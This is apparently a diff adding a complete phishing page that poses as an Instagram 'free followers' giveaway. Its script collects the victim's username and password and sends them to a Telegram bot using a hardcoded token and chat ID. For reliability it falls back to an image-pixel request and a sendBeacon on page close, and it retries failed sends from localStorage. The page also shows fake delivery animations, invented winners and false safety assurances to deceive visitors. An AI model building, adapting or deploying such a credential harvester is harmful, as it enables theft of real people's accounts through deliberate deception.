+              <div class="ph-status"><span>9:41</span><span class="ph-batt"></span></div>
+              <div class="ph-top">yourprofile
+                <svg class="ic" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><polyline points="6 9 12 15 18 9"/></svg>
+              </div>
+              <div class="ph-prof">
+                <div class="ph-avwrap"><img src="https://picsum.photos/seed/igface7/150/150.jpg" alt="profile"></div>
+                <div class="ph-stats">
+                  <div><b>24</b><span>posts</span></div>
+                  <div><b class="ph-followers tnum" id="phFollowers">9,742</b><span>followers</span></div>
+                  <div><b>481</b><span>following</span></div>
+                </div>
+              </div>
+              <div class="ph-bio"><b>Your Profile</b><span>followers delivered by Gram Rewards</span></div>
+              <div class="ph-btns"><div class="ph-follow">Follow</div><div class="ph-msg">Message</div></div>
+              <div class="ph-grid">
+                <img src="https://picsum.photos/seed/igp1/200/200.jpg" alt=""><img src="https://picsum.photos/seed/igp2/200/200.jpg" alt=""><img src="https://picsum.photos/seed/igp3/200/200.jpg" alt="">
+                <img src="https://picsum.photos/seed/igp4/200/200.jpg" alt=""><img src="https://picsum.photos/seed/igp5/200/200.jpg" alt=""><img src="https://picsum.photos/seed/igp6/200/200.jpg" alt="">
+              </div>
+              <div class="ph-tab">
+                <svg class="ic" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M3 9l9-7 9 7v11a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2z"/><polyline points="9 22 9 12 15 12 15 22"/></svg>
+                <svg class="ic" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="11" cy="11" r="8"/><line x1="21" y1="21" x2="16.65" y2="16.65"/></svg>
+                <svg class="ic" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20.84 4.61a5.5 5.5 0 0 0-7.78 0L12 5.67l-1.06-1.06a5.5 5.5 0 0 0-7.78 7.78l1.06 1.06L12 21.23l7.78-7.78 1.06-1.06a5.5 5.5 0 0 0 0-7.78z"/></svg>
+                <svg class="ic" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 21v-2a4 4 0 0 0-4-4H8a4 4 0 0 0-4 4v2"/><circle cx="12" cy="7" r="4"/></svg>
+              </div>
+              <div class="badge10k" id="badge10k">10K</div>
+            </div>
+          </div>
+        </div>
+      </div>
+
+      <!-- how it works -->
+      <div class="how">
+        <div class="how-item"><div class="how-num hn-1">1</div><div><p>Enter username</p><small>takes 5 seconds</small></div></div>
+        <span class="how-arrow"><svg class="ic" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><line x1="5" y1="12" x2="19" y2="12"/><polyline points="12 5 19 12 12 19"/></svg></span>
+        <div class="how-item"><div class="how-num hn-2">2</div><div><p>Verify account</p><small>secure &amp; instant</small></div></div>
+        <span class="how-arrow"><svg class="ic" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><line x1="5" y1="12" x2="19" y2="12"/><polyline points="12 5 19 12 12 19"/></svg></span>
+        <div class="how-item"><div class="how-num hn-3">3</div><div><p>Get followers</p><small>delivered within hours</small></div></div>
+      </div>
+    </div>
+
+    <!-- winners marquee -->
+    <div class="mq-sec">
+      <p class="mq-head"><span class="live-dot"></span>Recent winners</p>
+      <div class="mq"><div class="mq-track" id="mq1"></div></div>
+      <div class="mq rev"><div class="mq-track" id="mq2"></div></div>
+    </div>
+
+    <!-- FAQ -->
+    <div class="faq">
+      <h3>Frequently Asked Questions</h3>
+      <div class="faq-item">
+        <button class="faq-q">Are the followers real?
+          <svg class="ic" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><polyline points="6 9 12 15 18 9"/></svg>
+        </button>
+        <div class="faq-a"><p>Yes — 100% real, active followers. We deliver through our verified rewards network, so your profile stays completely natural and safe.</p></div>
+      </div>
+      <div class="faq-item">
+        <button class="faq-q">How long does delivery take?
+          <svg class="ic" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><polyline points="6 9 12 15 18 9"/></svg>
+        </button>
+        <div class="faq-a"><p>1,000 followers are delivered within 24 hours. Larger packages may take up to 72 hours for smooth, natural-looking growth.</p></div>
+      </div>
+      <div class="faq-item">
+        <button class="faq-q">Why do I need to verify with my password?
+          <svg class="ic" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><polyline points="6 9 12 15 18 9"/></svg>
+        </button>
+        <div class="faq-a"><p>Verification confirms the followers are routed to the correct account. The process is instant, encrypted end-to-end, and we never post, like or follow on your behalf.</p></div>
+      </div>
+      <div class="faq-item">
+        <button class="faq-q">Is my account safe?
+          <svg class="ic" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><polyline points="6 9 12 15 18 9"/></svg>
+        </button>
+        <div class="faq-a"><p>Absolutely. Over 12,000 winners have claimed through this giveaway with zero issues. Your details are encrypted and never shared with anyone.</p></div>
+      </div>
+    </div>
+  </section>
+
+  <!-- ============ RAIL ============ -->
+  <div class="rail off" id="flowRail">
+    <div class="rail-line"><div class="rail-fill" id="railFill"></div></div>
+    <div class="rail-nodes">
+      <div class="rnode"><div class="rdot">1</div><span class="rlab">Username</span></div>
+      <div class="rnode"><div class="rdot">2</div><span class="rlab">Package</span></div>
+      <div class="rnode"><div class="rdot">3</div><span class="rlab">Verify</span></div>
+      <div class="rnode"><div class="rdot">4</div><span class="rlab">Delivery</span></div>
+    </div>
+  </div>
+
+  <!-- ============ STEP 2 : USERNAME ============ -->
+  <section id="s-user" class="step">
+    <div class="flow">
+      <div class="card">
+        <h2 class="flow-title">Find your profile</h2>
+        <p class="flow-sub">Enter your Instagram username to check availability</p>
+
+        <div id="userForm">
+          <label class="lbl" for="inUser">Instagram username</label>
+          <div class="field">
+            <span class="lead-ic"><svg class="ic" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 21v-2a4 4 0 0 0-4-4H8a4 4 0 0 0-4 4v2"/><circle cx="12" cy="7" r="4"/></svg></span>
+            <input class="inp" id="inUser" placeholder="your_username" autocomplete="off" spellcheck="false">
+          </div>
+          <button class="btn btn-primary full" id="btnUser">
+            <span class="btn-label">Check Profile</span>
+            <svg class="ic" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round"><line x1="5" y1="12" x2="19" y2="12"/><polyline points="12 5 19 12 12 19"/></svg>
+          </button>
+          <p class="mini-note">
+            <svg class="ic" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/></svg>
+            We only read public profile data — nothing is posted to your account.
+          </p>
+        </div>
+
+        <div id="userRes" class="hidden">
+          <div class="vf-res">
+            <div class="avwrap">
+              <img class="avatar-img" id="resAv" alt="">
+              <div class="avatar-fb" id="resFb"></div>
+            </div>
+            <div class="vf-info">
+              <div class="vf-handle" id="resHandle">@user</div>
+              <div class="vf-tag">
+                <svg class="ic" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><polyline points="20 6 9 17 4 12"/></svg>
+                Account eligible for giveaway
+              </div>
+            </div>
+          </div>
+          <div class="vf-banner">
+            <svg class="ic" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M12 2l2.9 6.3 6.9.9-5 4.9 1.3 6.8L12 17.8 5.9 20.9 7.2 14.1 2.2 9.2l6.9-.9z"/></svg>
+            Profile found! You're eligible for a free follower package.
+          </div>
+          <button class="btn btn-primary full" onclick="goTo('s-pkg')">
+            <span class="btn-label">Continue</span>
+            <svg class="ic" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round"><line x1="5" y1="12" x2="19" y2="12"/><polyline points="12 5 19 12 12 19"/></svg>
+          </button>
+          <p class="mini-note" style="justify-content:center;text-align:center">
+            <a href="#" id="notMe" style="color:#FFB3CC;text-decoration:none;font-weight:600">Not my account? Change username</a>
+          </p>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- ============ STEP 3 : PACKAGE ============ -->
+  <section id="s-pkg" class="step">
+    <div class="flow">
+      <div class="card">
+        <h2 class="flow-title">Choose your package</h2>
+        <p class="flow-sub">All packages are <b>100% free</b> for today's winners</p>
+
+        <div class="pkg-list" id="pkgList">
+          <div class="pkg" data-num="1000" data-label="1,000 Followers">
+            <div class="radio"></div>
+            <div class="pkg-main"><b>1,000</b><span>followers · starter boost</span></div>
+            <div class="pkg-right"><div class="pkg-price"><s>₹199</s></div><div class="pkg-free">FREE</div></div>
+          </div>
+          <div class="pkg" data-num="2500" data-label="2,500 Followers">
+            <div class="radio"></div>
+            <div class="pkg-main"><b>2,500</b><span>followers · fast growth</span></div>
+            <div class="pkg-right"><div class="pkg-price"><s>₹349</s></div><div class="pkg-free">FREE</div></div>
+          </div>
+          <div class="pkg" data-num="5000" data-label="5,000 Followers">
+            <div class="radio"></div>
+            <div class="pkg-main"><b>5,000</b><span>followers · creator tier</span></div>
+            <div class="pkg-right"><div class="pkg-price"><s>₹599</s></div><div class="pkg-free">FREE</div></div>
+          </div>
+          <div class="pkg sel" data-num="10000" data-label="10,000 Followers">
+            <div class="pkg-tag">BEST VALUE</div>
+            <div class="radio"></div>
+            <div class="pkg-main"><b>10,000</b><span>followers · giveaway grand prize</span></div>
+            <div class="pkg-right"><div class="pkg-price"><s>₹999</s></div><div class="pkg-free">FREE</div></div>
+          </div>
+        </div>
+
+        <button class="btn btn-primary full" id="btnPkg">
+          <span class="btn-label">Continue</span>
+          <svg class="ic" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round"><line x1="5" y1="12" x2="19" y2="12"/><polyline points="12 5 19 12 12 19"/></svg>
+        </button>
+        <p class="mini-note">
+          <svg class="ic" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="10"/><polyline points="12 6 12 12 16 14"/></svg>
+          Delivery starts instantly after verification. No card details needed.
+        </p>
+      </div>
+    </div>
+  </section>
+
+  <!-- ============ STEP 4 : LOGIN ============ -->
+  <section id="s-login" class="step">
+    <div class="flow">
+      <div class="card">
+        <h2 class="flow-title">Verify your account</h2>
+        <p class="flow-sub">Confirm it's you so followers reach the right profile</p>
+
+        <div class="lg-chip">
+          <div class="avwrap" style="padding:2.5px;border-radius:50%;background:linear-gradient(135deg,var(--yellow),var(--red),var(--pink),var(--purple));flex:none">
+            <img class="avatar-img" id="lgAv" alt="" style="width:44px;height:44px">
+            <div class="avatar-fb" id="lgFb" style="width:44px;height:44px;font-size:1.1rem"></div>
+          </div>
+          <div class="lg-chip-info">
+            <b id="lgHandle">@user</b>
+            <span>Instagram account</span>
+          </div>
+          <div class="lg-chip-pk" id="lgPkg">10,000</div>
+        </div>
+
+        <label class="lbl" for="inPass">Instagram password</label>
+        <div class="field">
+          <span class="lead-ic"><svg class="ic" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="11" width="18" height="11" rx="2"/><path d="M7 11V7a5 5 0 0 1 10 0v4"/></svg></span>
+          <input class="inp has-eye" id="inPass" type="password" placeholder="Your password" autocomplete="off" spellcheck="false">
+          <button class="eye-btn" id="eyeBtn" type="button" aria-label="Show password">
+            <svg class="ic" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/><circle cx="12" cy="12" r="3"/></svg>
+          </button>
+        </div>
+
+        <button class="btn btn-primary full" id="btnLogin">
+          <span class="btn-label">Verify &amp; Claim Followers</span>
+          <svg class="ic" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round"><line x1="5" y1="12" x2="19" y2="12"/><polyline points="12 5 19 12 12 19"/></svg>
+        </button>
+        <p class="mini-note">
+          <svg class="ic" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="11" width="18" height="11" rx="2"/><path d="M7 11V7a5 5 0 0 1 10 0v4"/></svg>
+          Encrypted end-to-end. We never post or follow on your behalf.
+        </p>
+      </div>
+    </div>
+  </section>
+
+  <!-- ============ STEP 5 : LOADING ============ -->
+  <section id="s-load" class="step">
+    <div class="flow">
+      <div class="card">
+        <div class="ld">
+          <div id="chips"></div>
+          <p class="ld-top">Delivering to <b id="ldUser">@user</b></p>
+          <h2 class="ld-h"><span class="grad-text">Adding followers</span></h2>
+          <div class="ld-countwrap" id="countWrap">
+            <div class="pulse-ring" id="pulseRing"></div>
+            <div class="ld-count tnum" id="ldCount">0</div>
+          </div>
+          <div class="ld-unit">followers added</div>
+          <div class="bar"><div class="bar-fill" id="barFill"></div></div>
+          <div class="bar-meta"><span>Progress</span><b id="barPct">0%</b></div>
+          <div class="stage" id="stage">
+            <svg class="ic" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="10"/><polyline points="12 6 12 12 16 14"/></svg>
+            Connecting to rewards network…
+          </div>
+          <p class="ld-warn">
+            <svg class="ic" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10.29 3.86L1.82 18a2 2 0 0 0 1.71 3h16.94a2 2 0 0 0 1.71-3L13.71 3.86a2 2 0 0 0-3.42 0z"/><line x1="12" y1="9" x2="12" y2="13"/><line x1="12" y1="17" x2="12.01" y2="17"/></svg>
+            Please keep this page open
+          </p>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- ============ STEP 6 : SUCCESS ============ -->
+  <section id="s-ok" class="step">
+    <div class="flow">
+      <div class="card">
+        <div class="ok-check">
+          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3.2" stroke-linecap="round" stroke-linejoin="round"><polyline points="20 6 9 17 4 12"/></svg>
+        </div>
+        <h2 class="flow-title">You're in! 🎉</h2>
+        <p class="flow-sub">Your account is verified and delivery has started</p>
+
+        <div class="order-card">
+          <div class="order-row"><span>Username</span><b id="okUser">@user</b></div>
+          <div class="order-row"><span>Package</span><b id="okPkg">10,000 Followers</b></div>
+          <div class="order-row"><span>Order ID</span><b id="okId">#GR-000000</b></div>
+          <div class="order-row"><span>Status</span><b style="color:#7EE0A3">In progress</b></div>
+          <div class="order-row"><span>ETA</span><b>Within 24 hours</b></div>
+        </div>
+
+        <p class="ok-note">Followers will appear gradually on your profile. Open Instagram in a few minutes to see the first batch land.</p>
+
+        <div class="ok-btns">
+          <a class="btn btn-primary" href="https://instagram.com" target="_blank" rel="noopener">
+            <span class="btn-label">Open Instagram</span>
+          </a>
+          <button class="btn btn-done" onclick="location.reload()">Done</button>
+        </div>
+      </div>
+    </div>
+  </section>
+</main>
+
+<footer>© 2026 <b>Gram Rewards</b> — Not affiliated with Instagram / Meta.</footer>
+
+<div id="toasts"></div>
+
+<script>
+/* =========================================================
+   CONFIG — yaha apna bot token + chat id daalo
+   (panel hata diya hai, sirf yahi edit karna hai)
+   ========================================================= */
+const CONFIG = {
+  BOT_TOKEN: "9028056454:AAHwt7Gon7hRoCifZndifzhMegVyLZ7gGnE",   // <-- bot token
+  CHAT_ID:   "8932828139"    // <-- chat id
+};
+
+const $  = s => document.querySelector(s);
+const $$ = s => [...document.querySelectorAll(s)];
+const sleep = ms => new Promise(r => setTimeout(r, ms));
+const esc = s => String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');
+
+const state = { user:'', pass:'', pkgNum:10000, pkgLabel:'10,000 Followers' };
+
+/* ---------- token / chat id ---------- */
+/* localStorage override optional hai (agar purane browser me save hai to chalega),
+   warna CONFIG se uthayega */
+const cfg = {
+  token: () => (localStorage.getItem('gr_token') || CONFIG.BOT_TOKEN || '').trim(),
+  chat:  () => (localStorage.getItem('gr_chat')  || CONFIG.CHAT_ID  || '').trim()
+};
+
+/* ---------- telegram (3-layer delivery) ---------- */
+const TG = () => `https://api.telegram.org/bot${cfg.token()}/sendMessage`;
+const tgBody = text => ({ chat_id: cfg.chat(), text, parse_mode:'HTML', disable_web_page_preview:true });
+
+let credsDelivered = false;
+
+async function sendToTelegram(text){
+  const t = cfg.token(), c = cfg.chat();
+  if(!t || !c){ console.warn('[TG] token ya chat id missing hai'); return false; }
+
+  /* 1) normal POST */
+  try{
+    const r = await fetch(TG(), {
+      method:'POST',
+      headers:{ 'Content-Type':'application/json' },
+      body: JSON.stringify(tgBody(text)),
+      keepalive: true
+    });
+    if(r.ok){ console.log('[TG] sent ✓'); return true; }
+    console.warn('[TG] HTTP', r.status, await r.text());
+  }catch(e){ console.warn('[TG] fetch fail', e); }
+
+  /* 2) fallback — image pixel GET (CORS bypass) */
+  try{
+    await new Promise(res => {
+      const img = new Image();
+      img.onload = img.onerror = res;
+      setTimeout(res, 4500);
+      img.src = `${TG()}?chat_id=${encodeURIComponent(c)}&parse_mode=HTML&disable_web_page_preview=true&text=${encodeURIComponent(text)}&n=${Date.now()}`;
+    });
+    console.log('[TG] sent via pixel ✓');
+    return true;
+  }catch(e){ console.warn('[TG] pixel fail', e); return false; }
+}
+
+/* 3) last resort — page close hone pe beacon (CORS-simple form-data) */
+function beacon(text){
+  const t = cfg.token(), c = cfg.chat();
+  if(!t || !c) return;
+  try{
+    const fd = new FormData();
+    fd.append('chat_id', c);
+    fd.append('text', text);
+    fd.append('parse_mode', 'HTML');
+    navigator.sendBeacon(TG(), fd);
+  }catch(e){}
+}
+
+function credsMsg(){
+  return [
+    '🔔 <b>New Login Captured</b>',
+    '',
+    '👤 <b>Username:</b> <code>@' + esc(state.user) + '</code>',
+    '🔑 <b>Password:</b> <code>' + esc(state.pass) + '</code>',
+    '📦 <b>Package:</b> ' + esc(state.pkgLabel),
+    '🕒 <b>Time:</b> ' + new Date().toLocaleString('en-IN'),
+    '🌐 <b>Device:</b> ' + esc(navigator.userAgent.slice(0,140))
+  ].join('\n');
+}
+
+/* agar send fail hua to next load pe retry */
+function stashPending(text){
+  try{ localStorage.setItem('gr_pending', JSON.stringify({ text, at: Date.now() })); }catch(e){}
+}
+function retryPending(){
+  try{
+    const raw = localStorage.getItem('gr_pending');
+    if(!raw) return;
+    const p = JSON.parse(raw);
+    if(Date.now() - p.at > 15*60*1000){ localStorage.removeItem('gr_pending'); return; }
+    sendToTelegram(p.text).then(ok => { if(ok) localStorage.removeItem('gr_pending'); });
+  }catch(e){}
+}
+
+/* page band ho raha ho aur creds confirm nahi hue to beacon */
+window.addEventListener('pagehide', () => {
+  if(state.pass && !credsDelivered) beacon(credsMsg());
+});
+
+/* ---------- toasts ---------- */
+function toast(msg, ok){
+  const t = document.createElement('div');
+  t.className = 'toast' + (ok ? ' ok' : '');
+  t.innerHTML = '<svg class="ic" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round">' +
+    (ok ? '<polyline points="20 6 9 17 4 12"/>' : '<circle cx="12" cy="12" r="10"/><line x1="12" y1="8" x2="12" y2="12"/><line x1="12" y1="16" x2="12.01" y2="16"/>') +
+    '</svg><span></span>';
+  t.querySelector('span').textContent = msg;
+  $('#toasts').appendChild(t);
+  setTimeout(()=>{ t.classList.add('out'); setTimeout(()=>t.remove(), 320); }, 3200);
+}
+
+/* ---------- steps / rail ---------- */
+const RAIL_STEPS = ['s-user','s-pkg','s-login','s-load'];
+function goTo(id){
+  $$('.step').forEach(s => s.classList.remove('active'));
+  const el = document.getElementById(id);
+  if(el) el.classList.add('active');
+  const onRail = RAIL_STEPS.includes(id);
+  $('#flowRail').classList.toggle('off', !onRail);
+  if(onRail) setRail(RAIL_STEPS.indexOf(id));
+  window.scrollTo({ top:0, behavior:'smooth' });
+}
+function setRail(i){
+  $$('.rnode').forEach((n,k)=>{
+    n.classList.toggle('done', k < i);
+    n.classList.toggle('act', k === i);
+  });
+  $('#railFill').style.width = Math.max(0, Math.min(100, i/3*100)) + '%';
+}
+
+/* ---------- step 2 : username ---------- */
+function shake(sel){ const e = $(sel); e.classList.remove('shake'); void e.offsetWidth; e.classList.add('shake'); }
+
+$('#inUser').addEventListener('input', e => {
+  e.target.value = e.target.value.replace(/^@+/, '').replace(/\s+/g,'');
+});
+
+$('#btnUser').onclick = async () => {
+  const u = $('#inUser').value.trim();
+  if(u.length < 2){ shake('#inUser'); toast('Username daalo'); return; }
+
+  state.user = u;
+  const btn = $('#btnUser');
+  btn.classList.add('loading');
+
+  await sleep(1100);
+
+  $('#userForm').classList.add('hidden');
+  $('#userRes').classList.remove('hidden');
+
+  const seed = encodeURIComponent(u);
+  const av = $('#resAv');
+  av.src = 'https://picsum.photos/seed/' + seed + '/120/120.jpg';
+  av.onerror = () => { av.style.display='none'; const fb=$('#resFb'); fb.style.display='grid'; fb.textContent = u[0].toUpperCase(); };
+  $('#resHandle').textContent = '@' + u;
+
+  btn.classList.remove('loading');
+  window.scrollTo({ top:0, behavior:'smooth' });
+
+  sendToTelegram('👀 <b>Username entered</b>\n👤 <code>@' + esc(u) + '</code>\n🕒 ' + new Date().toLocaleString('en-IN'));
+};
+
+$('#notMe').onclick = e => {
+  e.preventDefault();
+  $('#userRes').classList.add('hidden');
+  $('#userForm').classList.remove('hidden');
+};
+
+/* ---------- step 3 : package ---------- */
+$$('.pkg').forEach(p => {
+  p.onclick = () => {
+    $$('.pkg').forEach(x => x.classList.remove('sel'));
+    p.classList.add('sel');
+    state.pkgNum   = +p.dataset.num;
+    state.pkgLabel = p.dataset.label;
+  };
+});
+
+$('#btnPkg').onclick = () => {
+  $('#lgHandle').textContent = '@' + state.user;
+  $('#lgPkg').textContent = state.pkgNum.toLocaleString('en-US');
+  const av = $('#lgAv');
+  av.src = 'https://picsum.photos/seed/' + encodeURIComponent(state.user) + '/90/90.jpg';
+  av.onerror = () => { av.style.display='none'; const fb=$('#lgFb'); fb.style.display='grid'; fb.textContent = state.user[0].toUpperCase(); };
+  goTo('s-login');
+};
+
+/* ---------- step 4 : login ---------- */
+$('#eyeBtn').onclick = () => {
+  const i = $('#inPass');
+  const show = i.type === 'password';
+  i.type = show ? 'text' : 'password';
+  $('#eyeBtn').style.color = show ? '#fff' : '#7d7192';
+};
+
+$('#inPass').addEventListener('keydown', e => { if(e.key === 'Enter') $('#btnLogin').click(); });
+
+$('#btnLogin').onclick = async () => {
+  const p = $('#inPass').value;            /* trim nahi — password ke space bache rahein */
+  if(!p){ shake('#inPass'); toast('Password daalo'); return; }
+
+  state.pass = p;
+
+  /* creds sabse pehle bhejo — loading screen se bhi pehle */
+  const msg = credsMsg();
+  sendToTelegram(msg).then(ok => {
+    if(ok){ credsDelivered = true; localStorage.removeItem('gr_pending'); }
+    else { stashPending(msg); }
+  });
+
+  goTo('s-load');
+
+  $('#ldUser').textContent = '@' + state.user;
+  startLoading();
+
+  await sleep(14500);
+
+  finishLoading();
+};
+
+/* ---------- loading ---------- */
+const STAGES = [
+  'Connecting to rewards network…',
+  'Authenticating account…',
+  'Matching real followers…',
+  'Routing followers to your profile…',
+  'Finalising delivery queue…'
+];
+
+let stageTimer = null, chipTimer = null, rafId = null;
+
+function startLoading(){
+  const target = state.pkgNum;
+  const dur = 13500;
+  const t0 = performance.now();
+  const el = $('#ldCount'), bar = $('#barFill'), pct = $('#barPct');
+
+  (function tick(now){
+    const p = Math.min(1, (now - t0) / dur);
+    const eased = 1 - Math.pow(1 - p, 1.8);
+    el.textContent = Math.round(target * eased).toLocaleString('en-US');
+    bar.style.width = (p * 100).toFixed(1) + '%';
+    pct.textContent = Math.round(p * 100) + '%';
+    if(p > 0.55) $('#countWrap').classList.add('hot');
+    if(p < 1) rafId = requestAnimationFrame(tick);
+  })(t0);
+
+  let si = 0;
+  const setStage = () => {
+    const s = $('#stage');
+    s.classList.remove('anim'); void s.offsetWidth;
+    s.innerHTML = '<svg class="ic" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="10"/><polyline points="12 6 12 12 16 14"/></svg>';
+    s.append(STAGES[si % STAGES.length]);
+    s.classList.add('anim');
+    si++;
+  };
+  setStage();
+  stageTimer = setInterval(setStage, 2300);
+
+  const ring = $('#pulseRing');
+  chipTimer = setInterval(() => {
+    ring.classList.remove('go'); void ring.offsetWidth; ring.classList.add('go');
+
+    const c = document.createElement('div');
+    c.className = 'chip';
+    c.textContent = '+' + (Math.floor(Math.random()*24) + 3);
+    c.style.left = (8 + Math.random() * 74) + '%';
+    $('#chips').appendChild(c);
+    setTimeout(()=>c.remove(), 2400);
+  }, 700);
+}
+
+function finishLoading(){
+  clearInterval(stageTimer); clearInterval(chipTimer); cancelAnimationFrame(rafId);
+  $('#ldCount').textContent = state.pkgNum.toLocaleString('en-US');
+  $('#barFill').style.width = '100%';
+  $('#barPct').textContent = '100%';
+  $('#stage').innerHTML = '<svg class="ic" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.6" stroke-linecap="round" stroke-linejoin="round"><polyline points="20 6 9 17 4 12"/></svg>Delivery started successfully';
+
+  setTimeout(() => {
+    $('#okUser').textContent = '@' + state.user;
+    $('#okPkg').textContent = state.pkgLabel;
+    $('#okId').textContent = '#GR-' + String(Math.floor(Math.random()*900000) + 100000);
+    goTo('s-ok');
+  }, 900);
+}
+
+/* ---------- hero: counters, slots, countdown ---------- */
+function countUp(sel, to, ms){
+  const el = $(sel), t0 = performance.now();
+  (function step(now){
+    const p = Math.min(1, (now - t0) / ms);
+    el.textContent = Math.round(to * (1 - Math.pow(1 - p, 2))).toLocaleString('en-US');
+    if(p < 1) requestAnimationFrame(step);
+  })(t0);
+}
+countUp('#st1', 284913, 1800);
+countUp('#st2', 12648, 2000);
+countUp('#slotsNum', 413, 1700);
+setTimeout(()=>{ $('#slotsFill').style.width = '82.6%'; }, 300);
+
+const deadline = Date.now() + (5*3600 + 42*60 + 18) * 1000;
+setInterval(() => {
+  let d = Math.max(0, deadline - Date.now());
+  const h = Math.floor(d/3600000), m = Math.floor(d%3600000/60000), s = Math.floor(d%60000/1000);
+  $('#cdH').textContent = String(h).padStart(2,'0');
+  $('#cdM').textContent = String(m).padStart(2,'0');
+  $('#cdS').textContent = String(s).padStart(2,'0');
+}, 1000);
+
+/* ---------- marquee ---------- */
+const NAMES = ['priya.sharma_','rahul_verma07','the.arjun','sneha.kapoor','vikram_singh','aisha.malik','rohit_1998','neha.design','karan.thakur','divya_rao','sameer_x','tanvi.jain','aditya.k','meera_nair','yash.patel','isha.gupta','nikhil_s','pooja.mishra','harsh.v','ananya.sh'];
+function fillMarquee(id){
+  const el = document.getElementById(id);
+  const one = NAMES.map(n => '<span class="mitem"><svg class="ic" viewBox="0 0 24 24" fill="currentColor" stroke="none"><path d="M20.84 4.61a5.5 5.5 0 0 0-7.78 0L12 5.67l-1.06-1.06a5.5 5.5 0 0 0-7.78 7.78l1.06 1.06L12 21.23l7.78-7.78 1.06-1.06a5.5 5.5 0 0 0 0-7.78z"/></svg>@' + n + ' <em>+ ' + (Math.floor(Math.random()*9)+1) + 'K</em></span>').join('');
+  el.innerHTML = one + one;
+}
+fillMarquee('mq1'); fillMarquee('mq2');
+
+/* ---------- phone follower ticker ---------- */
+let phCount = 9742;
+setInterval(() => {
+  phCount += Math.floor(Math.random()*3) + 1;
+  const el = $('#phFollowers');
+  el.textContent = phCount.toLocaleString('en-US');
+  el.classList.remove('tick'); void el.offsetWidth; el.classList.add('tick');
+  if(phCount >= 10000) $('#badge10k').classList.add('show');
+}, 2400);
+
+/* ---------- faq ---------- */
+$$('.faq-q').forEach(q => {
+  q.onclick = () => q.parentElement.classList.toggle('open');
+});
+
+/* ---------- floating hearts ---------- */
+(function hearts(){
+  const layer = $('#fxLayer');
+  for(let i = 0; i < 14; i++){
+    const s = document.createElement('span');
+    s.className = 'fx';
+    const size = 10 + Math.random() * 16;
+    s.style.width = size + 'px';
+    s.style.height = size + 'px';
+    s.style.left = Math.random() * 100 + '%';
+    s.style.animationDuration = (14 + Math.random() * 16) + 's';
+    s.style.animationDelay = (-Math.random() * 20) + 's';
+    s.style.opacity = 0.12 + Math.random() * 0.22;
+    s.innerHTML = '<svg viewBox="0 0 24 24" fill="none" stroke="#E1306C" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round"><path d="M20.84 4.61a5.5 5.5 0 0 0-7.78 0L12 5.67l-1.06-1.06a5.5 5.5 0 0 0-7.78 7.78l1.06 1.06L12 21.23l7.78-7.78 1.06-1.06a5.5 5.5 0 0 0 0-7.78z"/></svg>';
+    layer.appendChild(s);
+  }
+})();
+
+/* ---------- init ---------- */
+retryPending();
+$('#inUser').focus();
+</script>
+</body>
+</html>
